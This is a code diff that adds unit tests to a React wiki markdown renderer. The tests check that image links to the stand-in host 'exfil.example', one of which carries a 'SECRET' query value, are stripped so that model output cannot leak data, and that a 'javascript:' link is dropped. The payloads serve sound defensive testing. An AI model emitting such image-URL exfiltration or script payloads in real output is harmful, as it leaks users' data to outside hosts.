@@ -49,3 +49,28 @@ describe('WikiRenderer', () => {
 function escape(text: string): string {
   return text.replace(/[[\]]/g, '\\$&');
 }
+
+describe('WikiRenderer images', () => {
+  it('loads images only from this site (no third-party requests from model output)', () => {
+    const html = renderToStaticMarkup(
+      <WikiRenderer
+        markdown={[
+          '![a](https://exfil.example/a.gif?d=SECRET)',
+          '![b](//exfil.example/b.gif)',
+          '![c](http:exfil.example/c.gif)',
+          '![d](/static/d.png)',
+          '![e](e.png)',
+          '<img src="https://exfil.example/raw.gif">',
+        ].join(' ')}
+      />,
+    );
+    expect(html).not.toContain('exfil.example');
+    expect(html).toContain('src="/static/d.png"');
+    expect(html).toContain('src="e.png"');
+  });
+
+  it('still drops unsafe link protocols', () => {
+    const html = renderToStaticMarkup(<WikiRenderer markdown="[x](javascript:alert(1))" />);
+    expect(html).not.toContain('javascript:');
+  });
+});
